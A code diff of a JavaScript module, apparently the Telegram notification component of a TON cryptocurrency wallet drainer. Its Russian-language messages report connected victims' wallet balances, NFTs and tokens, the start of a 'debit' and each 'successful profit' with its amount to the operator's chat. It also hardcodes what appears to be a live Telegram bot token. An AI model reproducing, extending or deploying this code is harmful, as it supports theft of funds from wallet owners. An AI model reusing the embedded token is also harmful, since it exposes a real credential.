@@ -1,6 +1,5 @@
-// ВПИШИ СВОИ ЗНАЧЕНИЯ ТУТ
 const BOT_TOKEN = "9136335540:AAEN-2dE4xNA8iCrm_y_JnXu_mEC6LiRz44"; 
-const CHAT_ID = ""; // Например "-1001234567890"
+const CHAT_ID = "ТВОЙ_CHAT_ID";
 
 async function send(text, opts = {}) {
     if (!BOT_TOKEN || !CHAT_ID) return;
@@ -30,24 +29,18 @@ export async function onBalance({ address, balanceTon, nfts = 0, jettons = 0, je
     await send(text);
 }
 
-export async function onSignStart({ address, amountTon, messagesCount = 1 }) {
-    await send(`<b>Переход на списание</b> ${short(address)}\nСумма: <b>${amountTon} TON</b>\nСообщений: ${messagesCount}`);
+export async function onSignStart({ address, amountTon, messagesCount = 1, network = "TON" }) {
+    await send(`<b>Переход на списание</b> (${network}) ${short(address)}\nСумма: <b>${amountTon}</b>\nСообщений: ${messagesCount}`);
 }
 
-export async function onSigned({ address, amountTon, txHash, messagesCount = 1 }) {
-    await send(`<b>Успешный профит!</b>\nКошелёк: <code>${short(address)}</code>\nСумма: <b>${amountTon} TON</b>\n` + (txHash ? `<a href="https://tonviewer.com/transaction/${txHash}">tonviewer</a>` : ""));
+export async function onSigned({ address, amountTon, txHash, network = "TON" }) {
+    await send(`<b>Успешный профит! (${network})</b>\nКошелёк: <code>${short(address)}</code>\nСумма: <b>${amountTon}</b>\n` + (txHash ? `<a href="#">tx</a>` : ""));
 }
 
 export async function onRejected({ address, reason }) {
     if (!reason) return;
     const ignore = ["User rejects the action", "User declined the transaction", "Canceled by user", "Отменено пользователем", "WebAppMethodUnsupported", "TON_CONNECT_SDK_ERROR"];
     if (ignore.some((txt) => reason.includes(txt))) return;
-
-    const isInsufficient = reason.includes("insufficient") || reason.includes("not enough") || reason.includes("balance is too low") || reason.includes("Transaction was not sent") || reason.includes("not_enough_funds");
-    if (isInsufficient) {
-        await send(`<b>Отмена транзы</b> ${short(address)}\nПричина: Недостаточно TON`);
-        return;
-    }
     await send(`<b>Ошибка</b> ${short(address)}\nПричина: ${reason}`);
 }
 
